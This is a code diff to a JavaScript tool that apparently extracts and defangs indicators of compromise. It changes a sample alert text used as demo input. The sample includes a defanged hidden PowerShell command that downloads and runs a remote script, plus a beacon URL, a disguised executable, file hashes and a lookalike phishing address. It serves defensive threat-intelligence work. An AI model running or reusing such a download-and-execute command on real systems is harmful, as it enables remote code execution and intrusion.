@@ -4,7 +4,7 @@ import { $, copyButton, copyText, download, empty, h, live, pill } from "../ui.j
 const LABELS = { url: "URLs", domain: "Domains", ipv4: "IPv4 addresses", ipv6: "IPv6 addresses", email: "Email addresses", sha256: "SHA-256", sha1: "SHA-1", md5: "MD5", cve: "CVEs" };
 const DEFANGABLE = new Set(["url", "domain", "ipv4", "email"]); // IPv6 has no common defang form
 const SAMPLE = `[ALERT] Suspicious outbound connection - WKS-FIN-07
-powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('hxxp://185.220.101[.]4/stage.ps1')"
+powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('hxxp://203.0.113[.]66/stage.ps1')"
 Beacon: hxxps://cdn-msft-update[.]com/api/v2/check?id=88f1 every 60s
 Dropped C:\\Users\\Public\\invoice.pdf.exe  SHA256 9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
 MD5 5d41402abc4b2a76b9719d911017c592 / internal relay 10.20.3.15 / reply-to billing@paypa1-support[.]com
